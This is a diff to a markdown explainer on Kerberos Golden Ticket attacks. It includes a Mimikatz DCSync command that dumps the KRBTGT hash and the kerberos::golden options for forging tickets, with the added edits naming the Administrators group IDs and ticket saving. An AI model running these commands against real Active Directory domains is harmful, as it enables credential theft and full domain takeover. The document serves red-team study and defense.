@@ -28,9 +28,9 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 `mimikatz.exe "lsadump::dcsync /domain:mydomain.com /user:mydomain.com\KRBTGT"`
 
 **Options:**  
-/lsadump::dcsync - replicate credentials from Active Directory with a user session that have dcSync rights
-/domain — The FQDN of the domain  
-/user — The KRBTGT user  
+/lsadump::dcsync - replicate credentials from the active directory with a user session that have dcSync rights
+/domain — the FQDN of the domain  
+/user — the KRBTGT user  
 
 ### 2. Forge Kerberos tickets:  
 
@@ -38,12 +38,13 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 
 **Options:**  
 /kerberos::golden - create the golden ticket  
-/domain — The FQDN of the domain  
-/sid — The SID of the domain  
-/aes256 — The AES-256 password hash of the KRBTGT user (alternatively, /ntlm or /rc4 can be used for NTLM hashes, and /aes128 for AES-128)  
-/id - Group ID, 500 is the id from the Domain Admin  
+/domain — the FQDN of the domain  
+/sid — the SID of the domain  
+/aes256 — the AES-256 password hash of the KRBTGT user (alternatively, /ntlm or /rc4 can be used for NTLM hashes, and /aes128 for AES-128)  
+/id - the user RID, 500 is the id from the Domain Admin  
+/group - id of groups, 513,512,518,519,520 for the well-known Administators groups
 /user — The username to be impersonated  
-/ptt — Indicates that the forged ticket should be injected into the current session instead of being written to a file  
+/ptt — Indicates that the forged ticket should be injected into the current session instead of being written to a file. You also can save the ticket .kirbi with /ticket to a given location
 
 ### 3. Use the forged Kerberos tickets:
 
@@ -73,7 +74,7 @@ https://blog.quest.com/golden-ticket-attacks-how-they-work-and-how-to-defend-aga
 https://en.hackndo.com/kerberos-silver-golden-tickets/  
 https://dmcxblue.gitbook.io/red-team-notes-2-0/red-team-techniques/credential-access/t1558-steal-or-forge-kerberos-tickets/golden-ticket/  
 https://andreafortuna.org/2020/05/05/practical-approach-to-golden-ticket-attacks-five-useful-tools-one-technique/  
-
+https://tools.thehacker.recipes/mimikatz/modules/kerberos/golden
 
 
 
